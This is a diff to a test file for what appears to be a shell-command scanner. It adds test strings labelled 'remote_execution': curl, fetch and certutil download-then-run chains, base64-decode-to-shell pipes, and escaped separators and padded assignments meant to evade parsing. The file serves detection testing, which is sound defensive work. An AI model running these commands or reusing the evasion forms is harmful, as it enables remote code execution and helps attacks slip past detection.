@@ -376,6 +376,17 @@ _PAD = "a" * 600
         ('certutil "-f;" -urlcache [inert] a.exe & a.exe', "remote_execution"),
         (f'curl -o a [inert] ; X="{"b " * 300}" bash a', "remote_execution"),
         (f"curl -o a [inert] ; X='{'b ' * 300}' ./a", "remote_execution"),
+        # Escaped separators, unparsable assignments and more fetch output forms.
+        ("fetch a\\&b -o t [inert] && sh t", "remote_execution"),
+        ("certutil a^&b -urlcache [inert] a.exe & a.exe", "remote_execution"),
+        (f'curl -o a [inert] ; A=1 B="{"b " * 300}" ./a', "remote_execution"),
+        ('curl -o a [inert] ; X="' + '\\" ' * 150 + '" ./a', "remote_execution"),
+        (f"curl -o a [inert] ; X=$({'b ' * 300}) ./a", "remote_execution"),
+        (f'curl -o a [inert] ; env X="{"b " * 300}" ./a', "remote_execution"),
+        ("fetch --output=t [inert] && sh t", "remote_execution"),
+        ("fetch --output t [inert] && sh t", "remote_execution"),
+        ("fetch -ot [inert] && sh t", "remote_execution"),
+        ("fetch http://x.example/t ; sh t", "remote_execution"),
         # Loaders with an .exe suffix or many options before the URL.
         ("mshta.exe http://x.example/a.hta", "remote_execution"),
         ("msiexec.exe /i http://x.example/a.msi", "remote_execution"),
@@ -465,6 +476,12 @@ def test_fail_closed_forms(text, reason):
         "base64 --wrap=0 --ignore-garbage x y -d | bash",
         "base64 p. -d | sh",
         "base64 'a; b' -d | sh",
+        "base64 a\\;b -d | sh",
+        # The decode flag after a sentence end, at any distance from a pipe.
+        'x=$(base64 p. -d) ; sh -c "$x"',
+        "base64 p. -d > /tmp/p ; sh /tmp/p",
+        "base64 p. -d 2>&1 | sh",
+        "base64 p. -d " + "-i " * 300 + "| sh",
         "xxd " + "-c 4 " * 20 + "-r p | bash",
         "certutil " + "-f " * 20 + "-decode p.b64 run.cmd & run.cmd",
         # A quoted parenthesis does not end the substitution early.
@@ -552,6 +569,9 @@ def test_fail_closed_keeps_ordinary_setup(body):
         "base64 " + "-d " * 33000,
         "fetch " * 8000 + "-o " * 8000,
         "curl ; " + 'x="' * 30000,
+        "curl ; " + "env a=1 " * 12000,
+        "curl " + "; a='" * 20000,
+        "base64 " + "a\\ " * 30000 + "-d",
     ],
 )
 def test_fail_closed_scan_stays_fast(body):
